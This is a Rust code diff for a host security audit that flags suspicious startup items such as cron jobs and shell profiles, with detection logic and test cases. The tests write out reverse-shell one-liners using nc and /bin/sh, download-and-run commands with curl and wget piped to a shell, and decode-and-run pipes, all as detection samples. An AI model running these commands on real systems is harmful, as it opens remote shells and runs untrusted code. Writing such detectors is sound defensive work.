@@ -96,7 +96,7 @@ fn dotty(path: &str) -> bool {
 }
 
 /// The directories a program shouldn't run from.
-const TEMP: [&str; 4] = ["/tmp/", "/var/tmp/", "/dev/shm/", "/run/shm/"];
+pub(crate) const TEMP: [&str; 4] = ["/tmp/", "/var/tmp/", "/dev/shm/", "/run/shm/"];
 
 /// Socket inodes of packet and raw sockets, with the kind: from /proc/net/packet (the inode is
 /// the last column) and /proc/net/raw and raw6 (the tenth).
@@ -266,29 +266,29 @@ pub fn worst(v: &[Sign]) -> Option<Level> {
 }
 
 /// Hidden directories that hold ordinary per-user configuration: not a sign by themselves.
-const USUAL_DOT: [&str; 8] = [".config", ".local", ".ssh", ".bashrc", ".profile", ".bash_profile", ".zshrc", ".xprofile"];
+pub(crate) const USUAL_DOT: [&str; 8] = [".config", ".local", ".ssh", ".bashrc", ".profile", ".bash_profile", ".zshrc", ".xprofile"];
 
 /// The basename of a path.
-fn base(p: &str) -> &str {
+pub(crate) fn base(p: &str) -> &str {
     p.rsplit('/').next().unwrap_or(p)
 }
 
 /// Shells: the first word after their options is a script, and what follows -c is a command.
-const SHELLS: [&str; 8] = ["sh", "bash", "dash", "zsh", "ksh", "ash", "source", "."];
+pub(crate) const SHELLS: [&str; 8] = ["sh", "bash", "dash", "zsh", "ksh", "ash", "source", "."];
 /// Interpreters: the first word after their options is a script, unless an option gives the code
 /// itself (-c, -e, -E, -m).
-const INTERPRETERS: [&str; 9] = ["python", "perl", "ruby", "php", "node", "nodejs", "lua", "tclsh", "pypy"];
+pub(crate) const INTERPRETERS: [&str; 9] = ["python", "perl", "ruby", "php", "node", "nodejs", "lua", "tclsh", "pypy"];
 /// Programs that start another one: what follows their options is a command (for run-parts, the
 /// directory whose files it runs). With each, the options that take a value of their own
 /// (`nice -n 10 CMD`), from their manuals.
-const STARTERS: [(&str, &str); 31] = [
+pub(crate) const STARTERS: [(&str, &str); 31] = [
     ("exec", "a"), ("eval", ""), ("command", ""), ("time", "fo"), ("nohup", ""), ("setsid", ""), ("env", "uC"), ("sudo", "ugpCrtTUDRh"), ("doas", "uC"), ("su", "gGsw"), ("runuser", "ugGsw"),
     ("timeout", "sk"), ("nice", "n"), ("ionice", "cn"), ("chrt", "TPD"), ("taskset", ""), ("stdbuf", "ioe"), ("xargs", "InPdELsa"), ("flock", "wE"), ("chroot", ""), ("busybox", ""),
     ("systemd-run", "upEHM"), ("systemd-cat", "tp"), ("setpriv", ""), ("unshare", "SGRw"), ("nsenter", "tSG"), ("strace", "oepsuEabIOSPX"), ("ltrace", "oepsuaAFlnwx"), ("watch", "n"),
     ("run-parts", "a"), ("ld.so", ""),
 ];
 /// Their long options that take a value as the next word; the first six are the loader's (ld.so(8)).
-const VALUED: [&str; 11] = ["--library-path", "--preload", "--audit", "--argv0", "--inhibit-rpath", "--glibc-hwcaps-prepend", "--target", "--propagation", "--signal", "--reuid", "--regid"];
+pub(crate) const VALUED: [&str; 11] = ["--library-path", "--preload", "--audit", "--argv0", "--inhibit-rpath", "--glibc-hwcaps-prepend", "--target", "--propagation", "--signal", "--reuid", "--regid"];
 /// Shell words a command may follow.
 const KEYWORDS: [&str; 9] = ["if", "then", "else", "elif", "do", "while", "until", "!", "{"];
 
@@ -423,10 +423,10 @@ pub fn programs(cmd: &str) -> Vec<String> {
 
 /// The most of one command or script that is judged. Anybody can write a line of any length into
 /// their crontab or autostart files, which root's audit reads.
-const JUDGED: usize = 128 * 1024;
+pub(crate) const JUDGED: usize = 128 * 1024;
 
 /// The first [`JUDGED`] bytes of a text.
-fn start_of(text: &str) -> &str {
+pub(crate) fn start_of(text: &str) -> &str {
     let mut end = text.len().min(JUDGED);
     while !text.is_char_boundary(end) {
         end -= 1;
@@ -618,40 +618,6 @@ fn decodes_base64(t: &str) -> bool {
     words.iter().enumerate().any(|(i, w)| base(w) == "base64" && words[i + 1..].iter().take_while(|o| o.starts_with('-')).any(|o| decodes(o)))
 }
 
-/// Whether a script runs what base64 decodes in it: piped into a shell or an interpreter, given to
-/// one, to eval or to source on the same line or by way of a variable, or saved in a file that
-/// runs later. For a command that starts by itself decoding is sign enough ([`startup_signs`]); a
-/// script may read a password that way.
-pub fn runs_decoded(script: &str) -> bool {
-    let takes = |s: &str| {
-        s.split([' ', '(', '"', '\'', '|', '&', '`']).filter(|w| !w.is_empty()).any(|w| {
-            let bare = base(w).trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
-            SHELLS.contains(&base(w)) || INTERPRETERS.contains(&bare) || matches!(w, "eval" | "source" | "." | "exec")
-        })
-    };
-    let (mut files, mut vars): (HashSet<String>, HashSet<String>) = Default::default();
-    for line in commands(&plain_commands(script)).split(';') {
-        if !files.is_empty() && programs(line).iter().any(|p| files.contains(p)) {
-            return true;
-        }
-        let names = |s: &str| s.chars().take_while(|c| c.is_ascii_alphanumeric() || *c == '_').collect::<String>();
-        if !vars.is_empty() && line.split('$').skip(1).any(|v| vars.contains(&names(v.trim_start_matches('{')))) && takes(line) {
-            return true;
-        }
-        let Some(at) = line.find("base64").filter(|_| decodes_base64(line)) else { continue };
-        if piped_to_code(line, decodes_base64) || takes(&line[..at]) {
-            return true;
-        }
-        files.extend(files_saved(line));
-        let set = line.trim_start().trim_start_matches("export ").trim_start_matches("local ");
-        let name = names(set);
-        if !name.is_empty() && set[name.len()..].starts_with('=') {
-            vars.insert(name);
-        }
-    }
-    false
-}
-
 /// Signs on a startup item, from its command, file and detail text: a program in a temporary
 /// or unusual hidden directory, or the shapes of a download-and-run or a reverse shell
 /// (ATT&CK T1053.003 for cron, T1546.004 for shell profiles, T1059.004 for the shell, T1105 for
@@ -684,13 +650,17 @@ pub fn startup_signs(text: &str) -> Vec<String> {
     } else if commands(&t).split(';').any(|l| piped_to_code(l, decodes_text)) {
         v.push("decodes text and runs it: a way to hide a command".to_string());
     }
-    if t.contains("/dev/tcp/") || t.contains("/dev/udp/") || t.contains("bash -i") || t.contains("sh -i >&") || commands(&t).split(';').any(network_shell) {
-        v.push("has the shape of a reverse shell (/dev/tcp, nc -e, an interactive shell redirected)".to_string());
+    // (that a port answers is looked at by way of /dev/tcp as well: a shell has to be at the other end)
+    if commands(&t).split(';').any(network_shell) || crate::security::script::judge(text, false).iter().any(|s| s.what == crate::security::script::REVERSE) {
+        v.push(crate::security::script::REVERSE.to_string());
     }
-    if text.len() > JUDGED {
-        v.push(format!("is {} KB long, and only the start of it was judged: what follows is out of sight", text.len() / 1024));
-    }
+    v.extend(out_of_sight(text));
     v
+}
+
+/// What is said of a text longer than [`JUDGED`].
+pub(crate) fn out_of_sight(text: &str) -> Option<String> {
+    (text.len() > JUDGED).then(|| format!("is {} KB long, and only the start of it was judged: what follows is out of sight", text.len() / 1024))
 }
 
 #[cfg(test)]
@@ -875,6 +845,11 @@ mod tests {
         assert_eq!(startup_signs("/etc/profile.d/x.sh: /usr/lib/.cache-helper/run").len(), 1, "an odd hidden directory");
     }
 
+    /// Whether the audit calls a command an intruder's.
+    fn alarm(c: &str) -> bool {
+        !crate::security::persist::exec_signs(c).0.is_empty()
+    }
+
     /// Download-and-run in the forms cron jobs, profiles and droppers use; the same tools only
     /// reading data, checksums, and rsync over ssh give nothing.
     #[test]
@@ -899,6 +874,8 @@ mod tests {
             "cd /opt && curl -o upd http://203.0.113.9/a?b=1 && sh upd",
         ] {
             assert!(has(c, "downloads something"), "{c}");
+            // (a program is called curl, not CURL, where it runs)
+            assert!(alarm(c) || c.starts_with("BASH"), "{c}");
         }
         for c in [
             "curl -fsS https://hc-ping.com/uuid",
@@ -916,24 +893,30 @@ mod tests {
             "wget -q -O /etc/cloudflare/ips https://www.cloudflare.com/ips-v4 && systemctl reload nginx",
         ] {
             assert!(!has(c, "downloads something"), "{c}");
+            assert!(!alarm(c), "{c}");
         }
         for c in ["echo aGk= | base64  -d | sh", "base64 -di /x", "/usr/bin/base64 --decode x", "base64 -w0 -d", "echo x | BASE64 -D"] {
             assert!(has(c, "decodes base64"), "{c}");
         }
         for c in ["base64 -w0 /etc/x", "base64 /srv/data-d", "tar cz /srv | base64"] {
             assert!(!has(c, "decodes base64"), "{c}");
+            assert!(!alarm(c), "{c}");
         }
         for c in ["nc -e /bin/sh 203.0.113.9 4444", "/bin/nc.traditional -lvp 4444 -e /bin/sh", "ncat --exec /bin/sh 203.0.113.9 4444", "nc 203.0.113.9 4444 -e /bin/sh"] {
             assert!(has(c, "has the shape of a reverse"), "{c}");
+            assert!(alarm(c), "{c}");
         }
         for c in ["rsync -e ssh -a /srv backup:/srv", "rsync -e 'ssh -p 2222' -az /srv b:/srv", "nc -z localhost 22", "nc -l 9000"] {
             assert!(!has(c, "has the shape of a reverse"), "{c}");
+            assert!(!alarm(c), "{c}");
         }
         for c in ["cd /tmp; ./x", "cd /var/tmp && ./x -d", "cd /dev/shm||cd /run;./x"] {
             assert!(has(c, "runs something from a temporary"), "{c}");
+            assert!(alarm(c), "{c}");
         }
         for c in ["cd /tmp; rm -rf old", "cd /tmpfiles; ./x", "cd /srv; ./x"] {
             assert!(!has(c, "runs something from a temporary"), "{c}");
+            assert!(!alarm(c), "{c}");
         }
     }
 
@@ -946,7 +929,7 @@ mod tests {
                 let text = format!("{start}{}", unit.repeat(1_500_000 / unit.len()));
                 let t = std::time::Instant::now();
                 let (strong, weak) = crate::security::persist::exec_signs(&text);
-                runs_decoded(&text);
+                startup_signs(&text);
                 assert!(t.elapsed().as_secs() < 20, "{start:?} {unit:?}: {:?}", t.elapsed());
                 assert!(strong.iter().chain(&weak).any(|s| s.contains("only the start of it was judged")), "{unit:?}: says what it left out");
             }
@@ -975,6 +958,7 @@ mod tests {
             "wget -qO- http://203.0.113.9/x | \\\n  bash",
         ] {
             assert!(has(c, "downloads something"), "{c}");
+            assert!(alarm(c) || c.starts_with("BASH"), "{c}");
         }
         for c in [
             "curl -fsS https://hc.example/backup && /usr/local/bin/backup",
@@ -985,6 +969,7 @@ mod tests {
             "wget -P /srv https://x.example/list; /usr/local/bin/list",
         ] {
             assert!(!has(c, "downloads something"), "{c}");
+            assert!(!alarm(c), "{c}");
         }
         for c in [
             "mkfifo /run/f; cat /run/f | /bin/sh -i 2>&1 | nc 203.0.113.9 4444 > /run/f",
@@ -1004,6 +989,7 @@ mod tests {
             "nc /run/a.sock | sh",
         ] {
             assert!(has(c, "has the shape of a reverse"), "{c}");
+            assert!(alarm(c), "{c}");
         }
         for c in [
             "ssh -i /root/id backup 'nc -z db 5432'",
@@ -1017,12 +1003,15 @@ mod tests {
             "openssl s_client -connect localhost:443 < /dev/null | openssl x509 -noout -enddate",
         ] {
             assert!(!has(c, "has the shape of a reverse"), "{c}");
+            assert!(!alarm(c), "{c}");
         }
         for c in ["openssl enc -base64 -d -in /x | sh", "openssl base64 -d < /x | bash", "echo 6869 | xxd -r -p | sh", "base32 --decode /x | python3"] {
             assert!(has(c, "decodes"), "{c}");
+            assert!(alarm(c), "{c}");
         }
         for c in ["openssl enc -aes-256-cbc -d -in /srv/a -out /srv/b", "xxd -r -p /srv/hex > /srv/bin", "openssl enc -d -a -in /srv/a | gzip -d"] {
             assert!(!has(c, "decodes"), "{c}");
+            assert!(!alarm(c), "{c}");
         }
     }
 
